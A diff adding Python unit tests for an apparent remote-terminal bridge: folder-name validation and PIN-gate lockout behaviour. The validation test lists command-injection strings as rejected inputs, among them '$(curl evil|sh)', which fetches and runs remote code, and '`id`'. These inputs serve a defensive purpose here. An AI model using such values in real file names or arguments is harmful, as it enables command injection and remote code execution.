@@ -72,6 +72,12 @@ class SetupFileTest(unittest.TestCase):
         self.state = tempfile.mkdtemp(prefix="se30state")
         self.addCleanup(shutil.rmtree, self.state, True)
 
+    def test_folder_names_that_could_reach_the_shell_get_no_terminal(self):
+        for ok in ("claude30", "my project", "a.b-c_d+e@f,g=h"):
+            self.assertTrue(bridge.terminal_project_ok(ok), ok)
+        for bad in ("$(curl evil|sh)", "`id`", "a\"b", "a'b", "-rf", " lead", "x;y", "a$b"):
+            self.assertFalse(bridge.terminal_project_ok(bad), bad)
+
     def test_pin_rules_match_the_mac_dialog(self):
         # The Mac's PIN dialog takes 16 characters at most and no spaces.
         self.assertIsNone(bridge.pin_problem("s" * 16))
@@ -144,6 +150,23 @@ class PinGateTest(unittest.TestCase):
         cfg = read_json(path)
         cfg["failures"] = n
         write_json(path, cfg)
+
+    def test_new_setup_during_a_call_is_not_overwritten(self):
+        g = self.gate()                                   # a call is live
+        bridge.write_terminal_config(self.state, "sh", "new-pin-99")   # owner rotates the PIN
+        self.assertEqual(g.check(PIN)[0], "ok")           # still the old copy in memory
+        g2 = self.gate()
+        g.check("wrong-pin")                              # the old call saves its count
+        cfg = read_json(bridge.terminal_path(self.state))
+        self.assertEqual(cfg["salt"], g2.cfg["salt"])     # the new setup is still there
+        self.assertEqual(g.check("new-pin-99"), ("ok", 0))
+        self.assertEqual(g.check(PIN)[0], "bad")
+
+    def test_an_unsaved_count_locks_the_call(self):
+        g = self.gate()
+        os.remove(bridge.terminal_path(self.state))       # the state folder went away
+        self.assertEqual(g.check("wrong-pin"), ("locked", 0))
+        self.assertEqual(g.check(PIN), ("locked", 0))
 
     def test_good_pin_resets_the_stored_count(self):
         self.set_failures(4)
